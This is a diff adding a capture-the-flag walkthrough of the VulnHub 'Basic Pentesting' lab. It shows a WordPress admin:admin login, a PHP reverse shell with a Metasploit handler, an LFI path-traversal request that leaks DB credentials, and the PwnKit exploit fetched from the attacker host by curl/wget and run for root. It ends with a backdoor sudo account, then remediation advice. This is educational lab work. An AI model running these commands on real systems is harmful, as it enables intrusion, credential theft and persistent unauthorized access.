@@ -1,0 +1,268 @@
+# Basic Pentesting / VTSEC (VulnHub) — Walkthrough
+
+
+**Difficulty:** Easy–Medium
+**Target OS:** Linux
+**Category:** Boot2Root / Web Exploitation / Privilege Escalation / Persistence
+
+
+---
+
+## 1. Objective
+
+Enumerate the *Basic Pentesting* machine from boot, identify the web attack surface, compromise a WordPress installation, escalate to root via a known kernel/OS-level CVE, explore an additional web-app vulnerability as a side quest, and finally demonstrate a persistence technique. Intended as a teaching reference for a methodical enumeration → foothold → privesc → persistence workflow.
+
+---
+
+## 2. Environment Setup
+
+| Item | Value |
+|---|---|
+| Attacker machine | Kali Linux |
+| Target | Basic Pentesting (VulnHub) |
+| Network mode | Bridged Adapter  |
+| Attacker IP | `192.168.0.X` |
+| Target IP | `192.168.0.Y` (discovered via netdiscover) |
+
+
+sudo netdiscover
+```
+
+---
+
+## 3. Reconnaissance
+
+### 3.1 Manual Web Check
+
+As soon as the machine was up, every exposed webpage/port was browsed manually first, to get a feel for the application before running automated tooling.
+
+### 3.2 Nmap — HTTP Vulnerability Scripts
+
+An Nmap scan with the HTTP NSE vulnerability scripts was run against the discovered web port(s):
+
+```bash
+nmap -p80,8080 --script=http-enum,http-vuln* -sV  192.168.0.Y
+```
+
+This flagged an interesting, non-default path: **`/secret`** — noted for manual follow-up.
+
+### 3.3 Dirb — Directory Brute-Force
+
+```bash
+dirb http://192.168.0.Y/ /usr/share/wordlists/dirb/common.txt
+```
+
+The brute-force located a **WordPress installation** on the host, alongside confirming the `/secret` path found earlier.
+
+---
+
+## 4. WordPress Enumeration & Foothold
+
+### 4.1 Credential Brute-Force
+
+The WordPress login (`/wp-login.php`) was targeted with a basic credential attack. Default/weak credentials were in use:
+
+```
+Username: admin
+Password: admin
+```
+
+Login succeeded, granting full admin access to the WordPress dashboard.
+
+### 4.2 Uploading a PHP Reverse Shell
+
+With admin access to the WP dashboard (Appearance → Theme Editor, or Plugin upload), a PHP reverse shell payload (sourced via **WordPwn**-style tooling for generating/locating WordPress-compatible shells) was uploaded to the site.
+
+**Attacker — start a Metasploit multi/handler:**
+
+```bash
+msfconsole -q
+use exploit/multi/handler
+set payload php/meterpreter/reverse_tcp
+set LHOST 192.168.0.X
+set LPORT 4444
+run
+```
+
+**Trigger the shell** by requesting the uploaded PHP file directly via the browser:
+
+http://192.168.0.Y/wp-content/plugins/shell.php
+```
+
+This returned a callback to the Metasploit handler, resulting in a shell running as the web service account (e.g. `www-data`).
+
+```
+meterpreter > getuid
+```
+
+---
+
+## 5. Side Quest — Mail Masta 1.0 Unauthenticated LFI
+
+As an additional exercise beyond the main path, the **Mail Masta 1.0** WordPress plugin was installed/tested on the target to explore a known public vulnerability:
+
+- **Vulnerability:** Unauthenticated Local File Inclusion (LFI) via the unsanitized `pl` parameter in `count_of_send.php`.
+- **Impact:** Arbitrary local file read without authentication, by supplying a path traversal payload in the vulnerable parameter.
+
+Example request pattern (illustrative — adjust path to the installed plugin location):
+
+```
+http://192.168.0.Y/wp-content/plugins/mail-masta/count_of_send.php?pl=../../../../wp-config.php
+```
+
+This allowed reading `wp-config.php` and recovering **WordPress database connection details** (DB name, username, password, host), demonstrating how a single vulnerable plugin can leak full database credentials even when authentication on the main application is otherwise enforced.
+ 
+ DB_user = root
+ DB_password= arootmysqlpass
+ The password was visible in plain text, hence tried on ssh but unsucessful
+  
+
+---
+
+## 6. Shell Stabilization & Privilege Escalation Enumeration
+
+### 6.1 Upgrading the Shell
+
+The Meterpreter session was dropped into a system shell and upgraded to a full interactive TTY:
+
+```bash
+meterpreter > shell
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+### 6.2 Transferring LinPEAS
+
+```bash
+# Attacker
+python3 -m http.server 8000
+
+# Target
+cd /tmp
+curl http://192.168.0.X:8000/linpeas.sh -o linpeas.sh
+chmod +x linpeas.sh
+./linpeas.sh | tee linpeas_output.txt
+```
+
+### 6.3 Key Finding — PwnKit (CVE-2021-4034)
+
+LinPEAS flagged a root-owned, SUID **`pkexec`** binary at a vulnerable version — corresponding to **CVE-2021-4034 ("PwnKit")**, a local privilege escalation bug in Polkit caused by improper argument-count handling in `pkexec`, allowing environment variable injection and arbitrary code execution as root.
+
+---
+
+## 7. Exploitation — PwnKit (CVE-2021-4034)
+
+```bash
+# Attacker
+python3 -m http.server 8000
+
+# Target
+cd /tmp
+wget http://192.168.0.X:8000/PwnKit.c -O PwnKit.c
+gcc PwnKit.c -o PwnKit
+chmod +x PwnKit
+./PwnKit
+```
+
+**Result:**
+
+```
+id
+uid=0(root) gid=0(root) groups=0(root)
+```
+
+Root access obtained.
+
+---
+
+## 8. Persistence — Adding a Backdoor SSH-Capable Sudo User
+
+As a further exercise in demonstrating post-exploitation persistence (so root access survives a reboot or a patched PwnKit without needing to re-exploit), a new user account was created on the box and granted sudo privileges, then used to log in over SSH directly:
+
+```bash
+# From the root shell on target
+useradd -m -s /bin/bash backupadmin
+echo 'backupadmin:StrongP@ssw0rd!' | chpasswd
+usermod -aG sudo backupadmin
+```
+
+Confirming the account was correctly added to the sudoers group:
+
+```bash
+cat /etc/group | grep sudo
+```
+
+Login was then verified directly from the attacker machine over SSH:
+
+```bash
+ssh backupadmin@192.168.0.Y
+sudo -i
+id
+# uid=0(root) gid=0(root) groups=0(root)
+```
+
+This confirmed a durable, independent access path to root — a standard persistence technique and a good illustration for students of why **post-exploitation account auditing** (`/etc/passwd`, `/etc/sudoers`, `getent group sudo`) is a critical blue-team detection step.
+
+---
+
+## 9. Root Cause Analysis
+
+| Weakness | Detail |
+|---|---|
+| Weak WordPress credentials | `admin:admin` allowed full dashboard takeover with zero brute-force effort |
+| Unrestricted file upload via WP admin | Theme/plugin editor access let an attacker upload executable PHP directly |
+| Vulnerable outdated plugin (Mail Masta 1.0) | Unauthenticated LFI exposed `wp-config.php` and DB credentials |
+| Outdated Polkit package | `pkexec` vulnerable to CVE-2021-4034 |
+| No account-creation monitoring | A new sudo-capable user was added without triggering any alert |
+
+---
+
+## 10. Remediation Recommendations
+
+1. **Enforce strong, unique WordPress credentials** and enable login rate-limiting / lockout (e.g. via a plugin like Limit Login Attempts, or at the reverse-proxy/WAF layer).
+2. **Disable the Theme/Plugin editor** in `wp-config.php` (`define('DISALLOW_FILE_EDIT', true);`) to prevent direct code upload from the dashboard.
+3. **Remove or update vulnerable plugins.** Mail Masta 1.0 has a publicly known unauthenticated LFI — it should be removed or patched; maintain an inventory of installed plugins/versions and check them against CVE databases regularly.
+4. **Patch Polkit** to a version that resolves CVE-2021-4034.
+5. **Monitor `/etc/passwd`, `/etc/shadow`, and sudoers/group membership changes** with file integrity monitoring (e.g. `auditd`, Tripwire, OSSEC) to catch persistence attempts like the one demonstrated above.
+6. **Restrict SSH access** via key-based auth only, and disable password authentication where possible, to blunt the value of a newly created password-based backdoor account.
+
+---
+
+## 11. Timeline Summary
+
+| Step | Action |
+|---|---|
+| 1 | Manual review of all web pages on boot |
+| 2 | `nmap --script=http-vuln*` → discovered `/secret` |
+| 3 | `dirb` brute-force → located WordPress installation |
+| 4 | Brute-forced WP login → `admin:admin` |
+| 5 | Uploaded PHP reverse shell via WP dashboard, caught with Metasploit `multi/handler` |
+| 6 | *(Side quest)* Exploited Mail Masta 1.0 unauthenticated LFI → read `wp-config.php` → DB credentials |
+| 7 | Upgraded shell to full TTY, transferred LinPEAS |
+| 8 | LinPEAS flagged SUID `pkexec` → CVE-2021-4034 |
+| 9 | Compiled and ran PwnKit PoC → root |
+| 10 | Created a sudo-capable backdoor user, verified SSH + `sudo -i` login as root → persistence demonstrated |
+
+---
+
+## 12. Lessons for Students
+
+- Don't skip manual browsing before automated scanning — a path like `/secret` is the kind of thing `http-vuln*` NSE scripts or a quick look can surface before you even run a directory brute-force.
+- Default/weak CMS credentials (`admin:admin`) remain one of the most common real-world footholds — always test them early.
+- WordPress admin access is effectively RCE: the theme/plugin editor is a built-in file-write primitive once you're authenticated.
+- Treat every installed plugin as part of the attack surface — outdated or poorly known plugins (like Mail Masta) can leak credentials even when the "main" application is hardened.
+- PwnKit (CVE-2021-4034) continues to show up across many boot2root VMs — it's a near-universal check once you have any shell on an unpatched Linux box.
+- Persistence isn't just for attackers to exploit — practicing it (and then detecting it) teaches the blue-team side: watch account creation and sudo/group membership changes as high-value detection signals.
+
+---
+
+## References
+
+- CVE-2021-4034 — PwnKit: Local Privilege Escalation in polkit's pkexec
+  https://nvd.nist.gov/vuln/detail/CVE-2021-4034
+- Mail Masta <= 1.0 — Unauthenticated Local File Inclusion
+  https://wpscan.com/vulnerability/ (search: Mail Masta)
+- LinPEAS / PEASS-ng: https://github.com/carlospolop/PEASS-ng
+- VulnHub — Basic Pentesting: https://www.vulnhub.com/
+
+---
+
